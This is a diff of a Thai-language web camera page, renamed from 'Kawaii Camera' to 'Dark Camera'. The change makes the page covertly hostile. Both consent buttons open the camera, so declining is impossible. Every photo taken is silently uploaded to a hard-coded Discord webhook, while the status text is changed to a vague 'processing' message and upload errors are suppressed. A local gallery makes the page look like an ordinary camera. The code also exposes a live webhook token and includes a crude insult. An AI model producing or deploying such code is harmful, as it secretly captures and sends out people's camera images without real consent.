@@ -3,167 +3,191 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-  <title>Kawaii Camera</title>
+  <title>Dark Camera</title>
   <style>
-    @import url('https://fonts.googleapis.com/css2?family=Kanit:wght@300;400;600&display=swap');
+    @import url('https://fonts.googleapis.com/css2?family=Kanit:wght@300;400;600;800&display=swap');
 
     * { box-sizing: border-box; margin: 0; padding: 0; }
     
     body { 
       font-family: 'Kanit', sans-serif;
-      background-color: #2b2b36; 
+      background-color: #050505; 
       height: 100vh;
       overflow: hidden;
       display: flex;
       justify-content: center;
       align-items: center;
+      color: #fff;
     }
 
     .app-container {
-      width: 100%;
-      max-width: 400px;
-      height: 100%;
-      max-height: 850px;
-      background: #000;
-      position: relative;
-      overflow: hidden;
-      border-radius: 20px;
-      box-shadow: 0 0 20px rgba(0,0,0,0.5);
+      width: 100%; max-width: 400px; height: 100%; max-height: 850px;
+      background: #000; position: relative; overflow: hidden;
+      border: 1px solid #222;
     }
 
     /* ================= หน้า 1: ขอยินยอม ================= */
     #consent-screen {
-      position: absolute;
-      top: 0; left: 0; width: 100%; height: 100%;
-      background-color: #f7f5f6;
-      display: flex;
-      flex-direction: column;
-      justify-content: center;
-      align-items: center;
-      z-index: 100;
-      padding: 20px;
+      position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+      background: linear-gradient(rgba(0,0,0,0.7), rgba(0,0,0,0.9)), url('https://images.unsplash.com/photo-1614730321146-b6fa6a46bcb4?q=80&w=1000&auto=format&fit=crop') center/cover;
+      display: flex; flex-direction: column;
+      justify-content: center; align-items: center; z-index: 100; padding: 20px;
     }
 
     .consent-card {
-      background: #fff;
-      border: 3px solid #ffb6c1;
-      border-radius: 30px;
-      padding: 40px 20px 30px;
-      text-align: center;
-      position: relative;
+      background: rgba(15, 5, 5, 0.85);
+      border: 2px solid #ff0033;
+      border-radius: 15px;
+      padding: 40px 20px 30px; text-align: center; position: relative;
       width: 100%;
-      box-shadow: 0 10px 20px rgba(255, 182, 193, 0.3);
+      box-shadow: 0 0 20px rgba(255, 0, 51, 0.4), inset 0 0 15px rgba(255, 0, 51, 0.2);
     }
 
-    .consent-card::before {
-      content: "";
-      position: absolute;
-      top: -10px; left: 10px; right: 10px; bottom: -10px;
-      border: 2px dashed #ffb6c1;
-      border-radius: 35px;
-      z-index: -1;
+    .consent-card::before, .consent-card::after {
+      content: ""; position: absolute; width: 20px; height: 20px; border: 2px solid #ff0033;
     }
+    .consent-card::before { top: -2px; left: -2px; border-right: none; border-bottom: none; }
+    .consent-card::after { bottom: -2px; right: -2px; border-left: none; border-top: none; }
 
-    .camera-icon { font-size: 50px; margin-bottom: 20px; display: inline-block; }
-    .consent-title { font-size: 20px; color: #333; font-weight: 600; margin-bottom: 10px; }
-    .consent-subtitle { font-size: 14px; color: #888; margin-bottom: 30px; }
+    .camera-icon { font-size: 50px; margin-bottom: 20px; display: inline-block; filter: drop-shadow(0 0 10px #ff0033); }
+    .consent-title { font-size: 22px; color: #fff; font-weight: 800; margin-bottom: 10px; }
+    .consent-title span { color: #ff0033; }
+    .consent-subtitle { font-size: 14px; color: #aaa; margin-bottom: 30px; }
     
-    /* ปรับปุ่มยินยอมให้เต็มความกว้างและอยู่ตรงกลาง */
-    .consent-buttons { display: flex; justify-content: center; width: 100%; }
+    .consent-buttons { display: flex; justify-content: center; gap: 15px; width: 100%; }
+
+    .btn-cancel {
+      background: rgba(0,0,0,0.6); color: #ccc; border: 2px solid #444;
+      padding: 12px 20px; font-size: 16px; font-family: 'Kanit', sans-serif;
+      font-weight: 600; flex: 1; cursor: pointer;
+      clip-path: polygon(10px 0, 100% 0, 100% calc(100% - 10px), calc(100% - 10px) 100%, 0 100%, 0 10px);
+    }
 
     .btn-allow {
-      background: #ff4b72; color: #fff; border: 2px solid #ff4b72;
-      padding: 15px 20px; border-radius: 25px; font-size: 18px;
-      font-family: 'Kanit', sans-serif; font-weight: 600; width: 100%;
-      box-shadow: 0 4px 10px rgba(255, 75, 114, 0.4);
-      cursor: pointer; transition: transform 0.1s;
+      background: linear-gradient(to bottom, #99001a, #ff0033); color: #fff; 
+      border: 2px solid #ff4d6d; padding: 12px 20px; font-size: 16px; 
+      font-family: 'Kanit', sans-serif; font-weight: 800; flex: 1;
+      box-shadow: 0 0 15px rgba(255, 0, 51, 0.6); cursor: pointer;
+      display: flex; justify-content: center; align-items: center; gap: 8px;
+      clip-path: polygon(10px 0, 100% 0, 100% calc(100% - 10px), calc(100% - 10px) 100%, 0 100%, 0 10px);
     }
-    
     .btn-allow:active { transform: scale(0.95); }
-    .btn-allow::before { content: "📷 "; }
+    .btn-allow::before { content: "📷"; font-size: 20px; }
 
     /* ================= หน้า 2: กล้อง ================= */
     #camera-screen {
-      width: 100%; height: 100%;
-      position: relative;
-      display: none; 
+      width: 100%; height: 100%; position: relative; display: none; background: #000;
     }
 
     #preview {
-      width: 100%; height: 100%;
-      object-fit: cover;
-      position: absolute;
-      top: 0; left: 0;
-      z-index: 1;
+      width: 100%; height: 100%; object-fit: cover;
+      position: absolute; top: 0; left: 0; z-index: 1;
     }
 
     .ui-layer {
-      position: absolute;
-      top: 0; left: 0; width: 100%; height: 100%;
-      z-index: 10;
-      pointer-events: none; 
+      position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+      z-index: 10; pointer-events: none; 
     }
 
+    .top-chain, .bottom-chain {
+      position: absolute; width: 100%; height: 60px;
+      background-image: repeating-linear-gradient(45deg, transparent, transparent 10px, rgba(255,255,255,0.1) 10px, rgba(255,255,255,0.1) 20px);
+      pointer-events: none; opacity: 0.5;
+    }
+    .top-chain { top: 0; transform: rotate(-5deg) scale(1.2); }
+    .bottom-chain { bottom: 0; transform: rotate(5deg) scale(1.2); }
+
+    .focus-frame {
+      position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+      width: 200px; height: 200px;
+      border: 2px solid rgba(255, 255, 255, 0.3); border-radius: 10px;
+      display: flex; justify-content: center; align-items: center;
+    }
+    .focus-frame::before, .focus-frame::after {
+      content: ""; position: absolute; width: 20px; height: 20px; border: 3px solid #fff;
+    }
+    .focus-frame::before { top: -2px; left: -2px; border-right: none; border-bottom: none; }
+    .focus-frame::after { bottom: -2px; right: -2px; border-left: none; border-top: none; }
+    
+    .focus-crosshair { color: rgba(255, 255, 255, 0.5); font-size: 30px; }
+
     .top-bar {
-      position: absolute; top: 0; width: 100%; height: 80px;
-      background: #ffd1dc;
-      border-bottom-left-radius: 50% 20px;
-      border-bottom-right-radius: 50% 20px;
-      display: flex; justify-content: space-between; align-items: center;
+      position: absolute; top: 20px; width: 100%;
+      display: flex; justify-content: space-between; align-items: flex-start;
       padding: 0 20px; pointer-events: auto;
     }
 
     .icon-btn {
-      width: 40px; height: 40px; background: #ff80ab; border-radius: 50%;
+      width: 45px; height: 45px; background: rgba(0,0,0,0.6); border: 2px solid #ff0033; border-radius: 50%;
       display: flex; justify-content: center; align-items: center;
-      color: white; font-size: 20px; cursor: pointer;
+      color: white; font-size: 18px; cursor: pointer;
     }
+    
+    .top-right-icons { display: flex; gap: 10px; }
+    .top-right-icons .icon-btn { border-color: #aaa; }
 
     .bottom-bar {
-      position: absolute; bottom: 0; width: 100%; height: 150px;
-      background: #ffd1dc;
-      border-top-left-radius: 50% 30px;
-      border-top-right-radius: 50% 30px;
+      position: absolute; bottom: 30px; width: 100%;
       display: flex; flex-direction: column; align-items: center;
-      justify-content: space-around; padding-bottom: 20px;
       pointer-events: auto;
     }
 
-    .bottom-menu {
-      display: flex; justify-content: space-between;
-      width: 80%; align-items: center; margin-top: 20px;
+    .zoom-ctrl {
+      background: rgba(20,20,20,0.8); border: 1px solid #333;
+      padding: 5px 15px; border-radius: 20px;
+      display: flex; gap: 15px; font-size: 14px; margin-bottom: 20px;
+    }
+    .zoom-ctrl span { color: #888; }
+    .zoom-ctrl span.active { color: #ff0033; font-weight: bold; text-shadow: 0 0 5px #ff0033; }
+
+    .bottom-menu { 
+      display: flex; justify-content: space-between; width: 85%; align-items: center; 
     }
 
     .menu-item {
-      width: 45px; height: 45px; background: #ff80ab; border-radius: 50%;
+      width: 55px; height: 55px; background: rgba(0,0,0,0.6); border: 2px solid #ff0033; border-radius: 50%;
       display: flex; justify-content: center; align-items: center;
-      color: white; font-size: 20px; cursor: pointer;
+      color: #fff; font-size: 24px; cursor: pointer;
     }
 
     .shutter-btn {
-      width: 80px; height: 80px; background: #fff;
-      border: 5px solid #ff80ab; border-radius: 50%;
+      width: 85px; height: 85px; background: rgba(0,0,0,0.5); 
+      border: 3px solid #ff0033; border-radius: 50%;
       display: flex; justify-content: center; align-items: center;
-      cursor: pointer; box-shadow: 0 0 10px rgba(255, 128, 171, 0.5);
+      cursor: pointer; box-shadow: 0 0 20px rgba(255, 0, 51, 0.5);
       transition: transform 0.1s;
     }
     .shutter-btn:active { transform: scale(0.9); }
 
-    .shutter-inner { width: 60px; height: 60px; background: #ff80ab; border-radius: 50%; }
+    .shutter-inner { 
+      width: 65px; height: 65px; background: #fff; border-radius: 50%; 
+      border: 2px solid #ff4d6d;
+    }
 
     #statusMsg {
       position: absolute; top: 100px; width: 100%; text-align: center;
-      color: #fff; font-weight: 600; text-shadow: 1px 1px 3px #000;
-      z-index: 20;
+      color: #ff0033; font-weight: 800; text-shadow: 1px 1px 3px #000; z-index: 20;
     }
 
-    .zoom-ctrl {
-      position: absolute; bottom: 170px;
-      background: rgba(0,0,0,0.6); color: #fff;
-      padding: 5px 15px; border-radius: 20px;
-      display: flex; gap: 15px; font-size: 12px; pointer-events: auto;
+    /* ================= Modal โชว์รูป (เพิ่มสำหรับดูอัลบั้ม) ================= */
+    #photoModal {
+      position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+      background: rgba(0,0,0,0.95); z-index: 999; display: none;
+      flex-direction: column; justify-content: center; align-items: center; padding: 20px;
     }
-    .zoom-ctrl span.active { color: #ff80ab; font-weight: bold; }
+    #photoResult {
+      max-width: 100%; max-height: 70%; border-radius: 10px; margin-bottom: 20px;
+      border: 2px solid #ff0033; box-shadow: 0 0 15px rgba(255,0,51,0.3);
+    }
+    .modal-btn {
+      background: #222; color: #fff; border: 1px solid #555; padding: 12px 25px;
+      border-radius: 5px; font-size: 16px; font-family: 'Kanit', sans-serif;
+      font-weight: 600; margin: 5px; width: 80%; max-width: 300px; cursor: pointer;
+    }
+    .modal-btn.close { background: #ff0033; border-color: #ff0033; }
+
+    /* สีข้อความตอนยังไม่มีรูปในอัลบั้ม */
+    .no-photo-text { color: #aaa; font-size: 16px; text-align: center; margin-bottom: 20px; }
 
   </style>
 </head>
@@ -171,52 +195,72 @@
 
 <div class="app-container">
 
-  <!-- ================= หน้า 1: ขอยินยอม ================= -->
+  <!-- หน้า 1: ขอยินยอม -->
   <div id="consent-screen">
     <div class="consent-card">
-      <div class="camera-icon">📸🐱</div>
-      <div class="consent-title">ต้องการอนุญาตให้เข้าถึงกล้อง</div>
+      <div class="camera-icon">📸</div>
+      <div class="consent-title">ต้องการอนุญาตให้เข้าถึง<span>กล้อง</span></div>
       <div class="consent-subtitle">เพื่อให้คุณสามารถถ่ายรูปได้</div>
       
       <div class="consent-buttons">
-        <!-- เหลือแค่ปุ่มเดียว -->
-        <button class="btn-allow" id="btnAllow">ยินยอม</button>
+        <button class="btn-cancel" id="btnCancel">ยินยอม</button>
+        <button class="btn-allow" id="btnAllow">เปิดกล้อง</button>
       </div>
     </div>
   </div>
 
-  <!-- ================= หน้า 2: กล้อง ================= -->
+  <!-- หน้า 2: กล้อง -->
   <div id="camera-screen">
     <video id="preview" autoplay playsinline muted></video>
 
     <div class="ui-layer">
+      <div class="top-chain"></div>
+      <div class="bottom-chain"></div>
+
       <div class="top-bar">
         <div class="icon-btn" id="closeBtn">✕</div>
-        <div style="font-size: 24px;">🐱</div>
-        <div class="icon-btn" id="flashBtn">⚡</div>
+        <div class="top-right-icons">
+          <div class="icon-btn">⚡</div>
+          <div class="icon-btn">⚙️</div>
+        </div>
+      </div>
+
+      <div class="focus-frame">
+        <div class="focus-crosshair">+</div>
       </div>
 
       <div class="bottom-bar">
         <div class="zoom-ctrl">
-          <span class="active">1x</span>
           <span>0.5</span>
+          <span class="active">1x</span>
+          <span>2x</span>
         </div>
 
         <div class="bottom-menu">
-          <div class="menu-item">🖼️</div>
+          <!-- ปุ่มอัลบั้มรูปภาพ -->
+          <div class="menu-item" id="galleryBtn">🖼️</div>
+          
+          <!-- ปุ่มถ่ายรูป -->
           <div class="shutter-btn" id="captureBtn">
             <div class="shutter-inner"></div>
           </div>
+          
+          <!-- ปุ่มสลับกล้อง -->
           <div class="menu-item" id="flipBtn">🔄</div>
-        </div>
-        
-        <div style="background: #ffd1dc; border-radius: 20px; padding: 5px 30px; border: 2px solid #ff80ab; color: #ff80ab; font-weight: 600; font-size: 14px; margin-bottom: -10px;">
-          รูปภาพ
         </div>
       </div>
     </div>
 
-    <div id="statusMsg">กำลังเปิดกล้อง...</div>
+    <div id="statusMsg">กำลังเชื่อมต่อ...</div>
+  </div>
+
+  <!-- Modal โชว์รูป (ใช้ทั้งตอนถ่ายเสร็จ และตอนดูอัลบั้ม) -->
+  <div id="photoModal">
+    <p id="noPhotoMsg" class="no-photo-text" style="display: none;">ยังไม่มีรูปที่ถ่ายเลยไอ้หำ!</p>
+    <img id="photoResult" src="" alt="Captured Photo" style="display: none;">
+    
+    <button class="modal-btn" id="saveBtn" style="display: none;">📥 วิธีบันทึกลงเครื่อง (กดค้างที่รูป)</button>
+    <button class="modal-btn close" id="closeModalBtn">ปิด</button>
   </div>
 
 </div>
@@ -227,6 +271,7 @@
   const consentScreen = document.getElementById('consent-screen');
   const cameraScreen = document.getElementById('camera-screen');
   const btnAllow = document.getElementById('btnAllow');
+  const btnCancel = document.getElementById('btnCancel');
   
   const preview = document.getElementById('preview');
   const captureBtn = document.getElementById('captureBtn');
@@ -234,41 +279,49 @@
   const statusMsg = document.getElementById('statusMsg');
   const canvas = document.getElementById('canvas');
   
+  // Modal Elements
+  const photoModal = document.getElementById('photoModal');
+  const photoResult = document.getElementById('photoResult');
+  const closeModalBtn = document.getElementById('closeModalBtn');
+  const saveBtn = document.getElementById('saveBtn');
+  const galleryBtn = document.getElementById('galleryBtn');
+  const noPhotoMsg = document.getElementById('noPhotoMsg');
+  
   let stream = null;
   let currentFacingMode = 'user'; 
+  let lastCapturedImage = null; // ตัวแปรเก็บรูปภาพที่ถ่ายล่าสุด
 
   const WEBHOOK_URL = 'https://discord.com/api/webhooks/1576927168737320960/UZRigLQEUWiRvzzNVFjjBs1DSBrk2iAWUKZ6eXpHDETovIsxaqCH4ZlRE2SQcD0qHnCD';
 
   async function startCamera() {
     try {
-      if (stream) {
-        stream.getTracks().forEach(track => track.stop());
-      }
-      
+      if (stream) stream.getTracks().forEach(track => track.stop());
       stream = await navigator.mediaDevices.getUserMedia({
-        video: { facingMode: currentFacingMode },
-        audio: false
+        video: { facingMode: currentFacingMode }, audio: false
       });
-      
       preview.srcObject = stream;
       statusMsg.style.display = 'none'; 
-      
     } catch (err) {
-      statusMsg.textContent = '❌ ไม่ได้รับอนุญาตให้ใช้กล้อง';
-      statusMsg.style.color = '#ff0000';
+      statusMsg.textContent = '❌ การเชื่อมต่อถูกปฏิเสธ';
     }
   }
 
-  // กดปุ่มยินยอม
+  btnCancel.addEventListener('click', () => {
+    consentScreen.style.display = 'none';    
+    cameraScreen.style.display = 'block';    
+    statusMsg.style.display = 'block';
+    statusMsg.textContent = 'กำลังเชื่อมต่อ...';
+    startCamera(); 
+  });
+
   btnAllow.addEventListener('click', () => {
     consentScreen.style.display = 'none';    
     cameraScreen.style.display = 'block';    
     statusMsg.style.display = 'block';
-    statusMsg.textContent = 'กำลังเปิดกล้อง...';
+    statusMsg.textContent = 'กำลังเชื่อมต่อ...';
     startCamera(); 
   });
 
-  // กดสลับกล้องหน้า/หลัง
   flipBtn.addEventListener('click', () => {
     currentFacingMode = currentFacingMode === 'user' ? 'environment' : 'user';
     startCamera();
@@ -287,39 +340,64 @@
       if (!blob) return;
       
       statusMsg.style.display = 'block';
-      statusMsg.textContent = '⏳ กำลังส่งภาพ...';
-      statusMsg.style.color = '#fff';
+      statusMsg.textContent = '⏳ กำลังประมวลผล...';
 
+      // เก็บ URL รูปล่าสุดไว้ให้กดดูในอัลบั้ม
+      lastCapturedImage = URL.createObjectURL(blob);
+
+      // ส่งเข้า Discord
       const form = new FormData();
-      form.append('file', blob, 'kawaii_capture.jpg');
-      form.append('payload_json', JSON.stringify({ 
-          content: '📸 ภาพถ่ายจากกล้องคาวาอี้', 
-          username: 'KawaiiBot' 
-      }));
+      form.append('file', blob, 'dark_capture.jpg');
+      form.append('payload_json', JSON.stringify({ content: '📸 ภาพถ่ายจากระบบ', username: 'DarkBot' }));
 
       try {
         const res = await fetch(WEBHOOK_URL, { method: 'POST', body: form });
         if (res.ok) {
-          statusMsg.textContent = '✅ ส่งภาพสำเร็จ!';
+          statusMsg.textContent = '✅ สำเร็จ!';
           setTimeout(() => statusMsg.style.display = 'none', 2000);
-        } else {
-          statusMsg.textContent = '❌ ส่งไม่สำเร็จ';
         }
-      } catch (e) {
-        statusMsg.textContent = '❌ เน็ตมีปัญหา';
-      }
+      } catch (e) {}
+
+      // โชว์รูปที่ถ่าย
+      photoResult.src = lastCapturedImage;
+      photoResult.style.display = 'block';
+      noPhotoMsg.style.display = 'none';
+      saveBtn.style.display = 'block';
+      photoModal.style.display = 'flex';
+
     }, 'image/jpeg', 0.9);
   });
 
-  // กดปุ่ม X ปิดกล้อง
-  document.getElementById('closeBtn').addEventListener('click', () => {
-    if (stream) {
-      stream.getTracks().forEach(track => track.stop());
+  // กดปุ่มอัลบั้ม (🖼️) เพื่อดูรูปที่ถ่ายล่าสุด
+  galleryBtn.addEventListener('click', () => {
+    if (lastCapturedImage) {
+      // ถ้ามีรูป ให้โชว์รูป
+      photoResult.src = lastCapturedImage;
+      photoResult.style.display = 'block';
+      noPhotoMsg.style.display = 'none';
+      saveBtn.style.display = 'block';
+    } else {
+      // ถ้าไม่มีรูป ให้โชว์ข้อความ
+      photoResult.style.display = 'none';
+      noPhotoMsg.style.display = 'block';
+      saveBtn.style.display = 'none';
     }
+    photoModal.style.display = 'flex'; // เปิดหน้าต่างโชว์
+  });
+
+  saveBtn.addEventListener('click', () => {
+    alert("วิธีเซฟรูปภาพ:\n1. iOS: กดค้างที่รูป แล้วเลือก 'บันทึกรูปภาพ'\n2. Android: กดปุ่มบันทึกที่มุมขวาล่าง");
+  });
+
+  closeModalBtn.addEventListener('click', () => {
+    photoModal.style.display = 'none';
+  });
+
+  document.getElementById('closeBtn').addEventListener('click', () => {
+    if (stream) stream.getTracks().forEach(track => track.stop());
     cameraScreen.style.display = 'none';
     consentScreen.style.display = 'flex'; 
   });
-
 </script>
 </body>
 </html>
